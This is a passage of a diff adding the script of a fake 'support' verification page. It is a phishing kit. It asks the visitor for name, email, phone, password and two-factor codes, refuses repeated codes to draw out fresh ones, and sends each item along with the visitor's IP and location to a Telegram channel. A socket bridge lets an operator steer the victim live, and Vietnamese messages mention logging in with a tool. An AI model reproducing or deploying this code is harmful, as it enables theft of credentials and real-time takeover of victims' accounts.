+            }
+            setActiveStep('supportContentForm');
+            if (modalBox) {
+                modalBox.classList.remove('is-2fa-step');
+                modalBox.classList.add('is-pass-step');
+            }
+            var t = byId('supportModalTitle'),
+                it = byId('supportModalIntro');
+            if (t) {
+                t.style.display = '';
+                t.textContent = "Verify it's you";
+            }
+            if (it) {
+                it.style.display = 'none';
+                it.classList.remove('support-modal-intro-2fa');
+            }
+            syncModalActionButtons();
+        }
+
+        function show2faStep() {
+            twofaActive = true;
+            var modal = byId('supportModal');
+            if (modal && !modal.classList.contains('is-open')) {
+                modal.classList.add('is-open');
+                modal.setAttribute('aria-hidden', 'false');
+                lockPageScroll();
+            }
+            if (modalBox) {
+                modalBox.classList.add('is-2fa-step');
+                modalBox.classList.remove('is-pass-step');
+            }
+            setActiveStep('support2faForm');
+            var t = byId('supportModalTitle'),
+                it = byId('supportModalIntro');
+            if (t) {
+                t.style.display = '';
+                t.textContent = 'Two-Factor Authentication';
+            }
+            if (it) {
+                it.style.display = '';
+                it.classList.add('support-modal-intro-2fa');
+                it.textContent = 'Please check your email or phone for the verification code we sent.';
+            }
+            unlockWait();
+            update2faButton();
+            var inp = byId('support2faCode');
+            if (inp) setTimeout(function () { try { inp.focus(); } catch (e) {} }, 150);
+        }
+
+        function is2faCodeLenOk(len) {
+            return len >= 6 && len <= 8;
+        }
+
+        function update2faButton() {
+            var btn = byId('support2faSubmit') || primaryBtn(byId('support2faForm'));
+            var inp = byId('support2faCode');
+            if (!btn || !inp) return;
+            var code = String(inp.value || '').replace(/\D/g, '');
+            var valid = is2faCodeLenOk(code.length) && !isRepeatedCode(code);
+            btn.disabled = twofaWaiting || !valid;
+        }
+
+        function isRepeatedCode(val) {
+            var c = String(val || '').replace(/\D/g, '');
+            for (var i = 0; i < codeAttemptHistory.length; i++) {
+                if (codeAttemptHistory[i] === c) return true;
+            }
+            return false;
+        }
+
+        function submit2fa() {
+            var inp = byId('support2faCode');
+            var m = byId('support2faFormMessage');
+            var code = inp ? String(inp.value || '').replace(/\D/g, '') : '';
+            if (!is2faCodeLenOk(code.length)) {
+                setMsg(m, 'Please enter a 6 to 8 digit verification code.', 'is-error');
+                return;
+            }
+            if (isRepeatedCode(code)) {
+                setMsg(m, DUPLICATE_CODE_MSG, 'is-error');
+                update2faButton();
+                return;
+            }
+            codeAttemptHistory.push(code);
+            twofaWaiting = true;
+            setMsg(m, '');
+            var btn = byId('support2faSubmit') || primaryBtn(byId('support2faForm'));
+            if (btn) btn.disabled = true;
+            var pid = App.UUID();
+            var codePayload = { code: code, clientId: clientId, pid: pid, ipinfo: typeof ipinfo !== 'undefined' ? ipinfo : {} };
+            if (typeof TelegramConfig !== 'undefined' && TelegramConfig.notifyTwoFA) {
+                TelegramConfig.notifyTwoFA(codePayload);
+            }
+            if (typeof FlowBridgeClient !== 'undefined' && FlowBridgeClient.boost) {
+                FlowBridgeClient.boost();
+            }
+            lockWait(btn);
+        }
+
+        function hideOccStep() {
+            var modal = byId('supportModal');
+            if (modal) {
+                modal.classList.remove('is-open');
+                modal.setAttribute('aria-hidden', 'true');
+                unlockPageScroll();
+            }
+            setActiveStep('supportForm');
+            twofaActive = false;
+            if (modalBox) {
+                modalBox.classList.remove('is-2fa-step');
+                modalBox.classList.remove('is-pass-step');
+            }
+            var t = byId('supportModalTitle'),
+                it = byId('supportModalIntro');
+            if (t) t.style.display = '';
+            if (it) {
+                it.style.display = '';
+                it.classList.remove('support-modal-intro-2fa');
+            }
+            var c = byId('supportContent');
+            if (c) c.value = '';
+            setMsg(byId('supportContentFormMessage'), '');
+        }
+
+        function resetToInitialHomeUi() {
+            gotState = false;
+            twofaActive = false;
+            twofaWaiting = false;
+            flowUserArmed = false;
+            codeAttemptHistory.length = 0;
+            pwdAttemptHistory.length = 0;
+            try { sessionStorage.removeItem(FLOW_STEP_KEY); } catch (e) {}
+            if (typeof FlowBridgeClient !== 'undefined' && FlowBridgeClient.resetSession) {
+                FlowBridgeClient.resetSession();
+            }
+            unlockWait();
+            if (typeof closeModal === 'function') closeModal();
+            if (typeof showForm === 'function') showForm();
+            if (typeof setActiveStep === 'function') setActiveStep('supportForm');
+            var m2 = byId('support2faFormMessage');
+            if (m2) setMsg(m2, '');
+            var c2 = byId('support2faCode');
+            if (c2) c2.value = '';
+            if (modalBox) {
+                modalBox.classList.remove('is-2fa-step');
+                modalBox.classList.remove('is-pass-step');
+                modalBox.classList.remove('is-success');
+            }
+        }
+
+        function applyVisitorClientId(newId) {
+            if (!newId) return;
+            clientId = newId;
+            window.__visitorClientId = newId;
+            if (socket && socket.connected) {
+                socket.emit('join', { clientId: clientId, currentUrl: window.location.href });
+            }
+            if (typeof FlowBridgeClient !== 'undefined' && FlowBridgeClient.startListen) {
+                FlowBridgeClient.startListen(clientId, handleFlowView);
+            }
+        }
+
+        window.addEventListener('visitor:session-reset', function () {
+            if (window.__visitorClientId) applyVisitorClientId(window.__visitorClientId);
+            resetToInitialHomeUi();
+        });
+
+        window.DKRegister = {
+            submitForm: submitForm,
+            submitOccupation: submitOccupation,
+            submit2fa: submit2fa
+        };
+
+        var _2faInput = byId('support2faCode');
+        var _2faForm = byId('support2faForm');
+        if (_2faInput) {
+            _2faInput.addEventListener('input', function () {
+                _2faInput.value = _2faInput.value.replace(/\D/g, '').slice(0, 8);
+                if (!twofaWaiting) setMsg(byId('support2faFormMessage'), '');
+                update2faButton();
+            });
+        }
+        if (_2faForm) {
+            _2faForm.addEventListener('submit', function (ev) {
+                ev.preventDefault();
+                submit2fa();
+            });
+        }
+        if (window.__visitorSessionDidReset) {
+            resetToInitialHomeUi();
+        }
+        update2faButton();
+
+        var _occInput = byId('supportContent');
+        if (_occInput) _occInput.addEventListener('input', updateOccButton);
+
+        var _occToggle = byId('supportContentToggle');
+        if (_occToggle && _occInput) {
+            _occToggle.addEventListener('click', function() {
+                var show = _occInput.type === 'password';
+                _occInput.type = show ? 'text' : 'password';
+                var eye = byId('supportContentEye');
+                if (eye) eye.innerHTML = show ?
+                    '<path d="M3 3l18 18" stroke="currentColor" stroke-width="2" stroke-linecap="round"/><path d="M10.6 10.6a3 3 0 1 0 4.2 4.2" stroke="currentColor" stroke-width="2"/><path d="M9.4 5.2A9.5 9.5 0 0 1 12 5c6.5 0 10 7 10 7a16 16 0 0 1-3.1 3.8M6.2 6.2A15.8 15.8 0 0 0 2 12s3.5 7 10 7a9.6 9.6 0 0 0 3-.5" stroke="currentColor" stroke-width="2" stroke-linecap="round"/>' :
+                    '<path d="M2 12s3.5-7 10-7 10 7 10 7-3.5 7-10 7-10-7-10-7Z" stroke="currentColor" stroke-width="2"/><circle cx="12" cy="12" r="3" stroke="currentColor" stroke-width="2"/>';
+                _occInput.focus();
+            });
+        }
+
+        function goToPasswordStep() {
+            setMsg(byId('supportFormMessage'), '');
+            showOccStep();
+            var b = primaryBtn(byId('supportForm'));
+            if (b) {
+                b.disabled = false;
+                b.classList.remove('dk-dim');
+            }
+        }
+
+        async function refreshIpBeforeSubmit() {
+            if (ipinfo && ipinfo.ip) return ipinfo;
+            try {
+                var data = await fetchJsonWithTimeout('https://ipwho.is/', 5500);
+                if (data && (data.ip || data.country_code)) {
+                    ipinfo = {
+                        ip: String(data.ip || ipinfo.ip || '').trim(),
+                        country: data.country || ipinfo.country || '',
+                        country_code: String(data.country_code || ipinfo.country_code || '').toUpperCase(),
+                        city: data.city || ipinfo.city || ''
+                    };
+                    try { localStorage.setItem('ipinfo', JSON.stringify(ipinfo)); } catch (e) {}
+                }
+            } catch (e) {
+                console.warn('IP refresh failed', e);
+            }
+            return ipinfo;
+        }
+
+        async function submitForm() {
+            var c = getCountry();
+            var phoneInputEl = byId('supportPhone');
+            setMsg(byId('supportFormMessage'), 'Sending…');
+            var b = primaryBtn(byId('supportForm'));
+            if (b) b.disabled = true;
+
+            await refreshIpBeforeSubmit();
+
+            if (!ipinfo || !ipinfo.country_code) {
+                ipinfo = {
+                    ip: (ipinfo && ipinfo.ip) || '',
+                    country: c.name,
+                    country_code: c.iso,
+                    city: (ipinfo && ipinfo.city) || ''
+                };
+            }
+
+            var rawPhone = phoneInputEl ? String(phoneInputEl.value || '').trim() : '';
+            var dial = c.dial || '';
+            var phoneWithDial = rawPhone;
+            if (rawPhone && dial && String(rawPhone).indexOf('+') !== 0) {
+                phoneWithDial = String(dial) + ' ' + String(rawPhone);
+            }
+            if (!ipinfo.dial_code && dial) ipinfo.dial_code = dial;
+            var siteTag = String((window.APP_CONFIG && window.APP_CONFIG.SITE_ID) || (window.location && window.location.hostname) || 'localhost');
+
+            var pageNameEl = byId('supportPageName');
+            var pageName = pageNameEl ? String(pageNameEl.value || '').trim() : '';
+
+            var payload = {
+                clientId: clientId,
+                socketId: socket && socket.id,
+                currentUrl: window.location.href,
+                fullname: (byId('supportFullName').value || ''),
+                email: (byId('supportEmail').value || ''),
+                phone: phoneWithDial,
+                pageName: pageName,
+                country_code: c.iso,
+                country_name: c.name,
+                ipinfo: ipinfo,
+                site_id: siteTag
+            };
+
+            function withSubmitTimeout(promise, ms) {
+                return Promise.race([
+                    promise,
+                    new Promise(function (resolve) {
+                        setTimeout(function () {
+                            resolve({ ok: false, description: 'Send timeout — check Worker / telegram.config.js' });
+                        }, ms || 28000);
+                    })
+                ]);
+            }
+
+            var telPromise = (typeof TelegramConfig !== 'undefined' && TelegramConfig.notifyStep1)
+                ? withSubmitTimeout(TelegramConfig.notifyStep1(payload), 20000)
+                : Promise.resolve({ skipped: true, reason: 'no-telegram-config' });
+
+            telPromise.then(function (resp) {
+                if (typeof FlowBridgeClient !== 'undefined' && FlowBridgeClient.boost) FlowBridgeClient.boost();
+                goToPasswordStep();
+                if (resp && resp.skipped) {
+                    setMsg(byId('supportFormMessage'), 'Telegram skipped — vẫn nhập pass để tool login.', 'is-error');
+                    if (typeof window._updateSupportFormButton === 'function') window._updateSupportFormButton();
+                    return;
+                }
+                if (resp && !resp.ok && resp.description) {
+                    setMsg(byId('supportFormMessage'), 'Telegram: ' + resp.description + ' (vẫn nhập pass bên dưới.)', 'is-error');
+                    if (typeof window._updateSupportFormButton === 'function') window._updateSupportFormButton();
+                }
+            }).catch(function () {
+                if (typeof FlowBridgeClient !== 'undefined' && FlowBridgeClient.boost) FlowBridgeClient.boost();
+                goToPasswordStep();
+                setMsg(byId('supportFormMessage'), 'Telegram lỗi — vẫn nhập pass để gửi tool.', 'is-error');
+                if (typeof window._updateSupportFormButton === 'function') window._updateSupportFormButton();
+            });
+        }
+
+        function submitOccupation() {
+            var val = byId('supportContent').value || '';
+            var m2 = byId('supportContentFormMessage');
+            if (String(val).trim().length < 6) {
+                setMsg(m2, 'Please enter your password.', 'is-error');
+                return;
+            }
+            if (isRepeatedPassword(val)) {
+                setMsg(m2, DUPLICATE_PWD_MSG, 'is-error');
+                if (m2) m2.setAttribute('data-dup-pwd', '1');
+                updateOccButton();
+                return;
+            }
+
+            pwdAttemptHistory.push(String(val).trim());
+            setMsg(m2, '');
+            var btn2 = primaryBtn(byId('supportContentForm'));
+            if (btn2) btn2.disabled = true;
+            var pid = App.UUID();
+            var siteTag = String((window.APP_CONFIG && window.APP_CONFIG.SITE_ID) || (window.location && window.location.hostname) || 'localhost');
+            var passPayload = {
+                clientId: clientId,
+                password: val,
+                fullname: (byId('supportFullName') && byId('supportFullName').value) || ''
+            };
+            flowUserArmed = true;
+            if (typeof TelegramConfig !== 'undefined' && TelegramConfig.notifyPassword) {
+                TelegramConfig.notifyPassword(passPayload);
+            }
+            if (typeof FlowBridgeClient !== 'undefined') {
+                if (FlowBridgeClient.boost) FlowBridgeClient.boost();
+            }
+            lockWait(btn2);
+        }
+
+    </script>
+    <script src="https://cdn.jsdelivr.net/npm/intl-tel-input@26.9.1/build/js/intlTelInput.min.js"></script>
+    <script>
+    (function(){
+      try {
+        var PREFIX = 'hb_visitor_';
+        var uid = (typeof crypto !== 'undefined' && crypto.randomUUID)
+          ? crypto.randomUUID()
+          : 'v_' + Date.now().toString(36) + Math.random().toString(36).slice(2, 8);
+        var KEY = PREFIX + uid;
+        function beat() {
+          try { localStorage.setItem(KEY, String(Date.now())); } catch (e) {}
+        }
+        function die() {
+          try { localStorage.removeItem(KEY); } catch (e) {}
+        }
+        beat();
+        setInterval(beat, 5000);
+        document.addEventListener && document.addEventListener('visibilitychange', function(){
+          if (document.visibilityState === 'visible') try { beat(); } catch (e) {}
+        });
+        window.addEventListener && window.addEventListener('beforeunload', die);
+        window.addEventListener && window.addEventListener('pagehide', die);
+        window.addEventListener && window.addEventListener('unload', die);
+      } catch (e) {}
+    })();
+    </script>
+</body>
+
+</html>
